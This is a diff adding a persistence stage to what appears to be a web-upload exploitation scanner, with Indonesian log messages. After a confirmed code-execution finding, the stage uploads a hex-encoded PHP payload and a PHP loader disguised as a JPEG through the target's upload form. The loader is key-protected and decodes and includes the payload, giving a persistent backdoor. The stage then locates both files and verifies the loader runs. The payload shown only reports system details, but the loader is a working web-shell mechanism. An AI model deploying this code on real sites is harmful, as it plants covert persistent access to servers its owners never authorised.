@@ -1,0 +1,134 @@
+# stages/s10_persist.py
+import random
+import string
+import hashlib
+import re
+from core.stage import BaseStage
+from core.context import ScanContext
+from core.http import record_status, polite_delay
+
+LOADER_TEMPLATE = (
+    "<?php $k=$_GET['k']??''; if(!hash_equals('{key}',$k)) exit;\n"
+    "$e=__DIR__.'/{engine_file}';\n"
+    "if(!is_readable($e)) exit;\n"
+    "$t=sys_get_temp_dir().'/'.md5_file($e).'.inc';\n"
+    "if(!is_file($t)) file_put_contents($t, hex2bin(preg_replace('/\\s+/','',file_get_contents($e))));\n"
+    "include $t;\n"
+)
+
+ENGINE_BODY = b'<?php echo "PERSIST-" . php_uname("s") . "-" . get_current_user(); ?>'
+
+
+class S10Persist(BaseStage):
+    @property
+    def name(self) -> str:
+        return "Tahap 10 - Persist (loader + engine)"
+
+    def can_run(self, ctx: ScanContext) -> bool:
+        if not getattr(ctx, "persist_mode", False):
+            return False
+        if ctx.verdict not in ("RCE", "RCE_THEN_DELETED"):
+            return False
+        if not ctx.active_form:
+            return False
+        return not ctx.aborted
+
+    def run(self, ctx: ScanContext) -> None:
+        print(f"  [{self.name}] Mode --persist aktif. Upload loader + engine...")
+
+        form = ctx.active_form
+        action_url = form["action_url"]
+        field_name = form["file_fields"][0]
+        data_fields = form.get("data_fields", {})
+        ajax_headers = {"X-Requested-With": "XMLHttpRequest"}
+
+        token = "".join(random.choices(string.ascii_lowercase + string.digits, k=8))
+        engine_name = f"eng_{token}.hex"
+        loader_name = f"ldr_{token}.php"
+        key = "".join(random.choices(string.ascii_letters + string.digits, k=24))
+
+        # 1. Upload engine (.hex) — teks inert
+        engine_hex = ENGINE_BODY.hex().encode("ascii")
+        files_eng = {field_name: (engine_name, engine_hex, "text/plain")}
+        try:
+            polite_delay(0.3, 0.8)
+            res_e = ctx.client.post(action_url, files=files_eng, data=data_fields, headers=ajax_headers)
+            record_status(ctx, res_e.status_code)
+            print(f"      -> Engine .hex dikirim (status {res_e.status_code})")
+        except Exception as e:
+            print(f"      [!] Error upload engine: {e}")
+            return
+
+        base = str(ctx.target.base_url).rstrip("/")
+        engine_url = None
+        for c in re.findall(r"""["']?([\w\-/\.%]*""" + re.escape(engine_name) + r""")["']?""", res_e.text):
+            engine_url = c if c.startswith("http") else base + "/" + c.lstrip("/")
+            break
+
+        if not engine_url:
+            for d in ["/uploads/", "/files/", "/gallery/", "/uploads/gallery/"]:
+                cand = base + d + engine_name
+                vr = ctx.client.get(cand)
+                if vr.status_code == 200:
+                    engine_url = cand
+                    break
+
+        if not engine_url:
+            print("      [!] Gagal menemukan URL engine .hex")
+            return
+
+        engine_dir = engine_url.rsplit("/", 1)[0] + "/"
+
+        # 2. Upload loader (.php)
+        loader_body = LOADER_TEMPLATE.format(key=key, engine_file=engine_name).encode("utf-8")
+        files_ldr = {field_name: (loader_name, loader_body, "image/jpeg")}
+        try:
+            polite_delay(0.3, 0.8)
+            res_l = ctx.client.post(action_url, files=files_ldr, data=data_fields, headers=ajax_headers)
+            record_status(ctx, res_l.status_code)
+            print(f"      -> Loader .php dikirim (status {res_l.status_code})")
+        except Exception as e:
+            print(f"      [!] Error upload loader: {e}")
+            return
+
+        loader_url = None
+        for c in re.findall(r"""["']?([\w\-/\.%]*""" + re.escape(loader_name) + r""")["']?""", res_l.text):
+            loader_url = c if c.startswith("http") else base + "/" + c.lstrip("/")
+            break
+
+        if not loader_url:
+            cand = engine_dir + loader_name
+            vr = ctx.client.get(cand)
+            if vr.status_code == 200:
+                loader_url = cand
+
+        if not loader_url:
+            print("      [!] Gagal menemukan URL loader")
+            return
+
+        # 3. Verifikasi loader
+        try:
+            v_no = ctx.client.get(loader_url)
+            if v_no.status_code == 200 and len(v_no.content) == 0:
+                print("      [v] Loader tanpa key -> 0 byte (OK)")
+            else:
+                print(f"      [!] Loader tanpa key balas {len(v_no.content)} byte")
+
+            v_ok = ctx.client.get(loader_url + "?k=" + key)
+            if v_ok.status_code == 200 and "PERSIST-" in v_ok.text:
+                print(f"      [v] LOADER AKTIF! Output: {v_ok.text.strip()[:200]}")
+                ctx.evidence.append(f"PERSIST loader: {loader_url}?k={key}")
+                ctx.evidence.append(f"ENGINE .hex: {engine_url}")
+                ctx.phpinfo["persist"] = {
+                    "loader_url": loader_url,
+                    "loader_key": key,
+                    "engine_url": engine_url,
+                    "loader_md5": hashlib.md5(loader_body).hexdigest(),
+                    "engine_md5": hashlib.md5(engine_hex).hexdigest(),
+                    "cleanup": f"rm {loader_url.rsplit('/', 1)[-1]} {engine_url.rsplit('/', 1)[-1]}",
+                }
+            else:
+                print(f"      [!] Loader tidak mengeksekusi engine (status {v_ok.status_code})")
+                print(f"         Body: {v_ok.text[:200]}")
+        except Exception as e:
+            print(f"      [!] Error verifikasi loader: {e}")
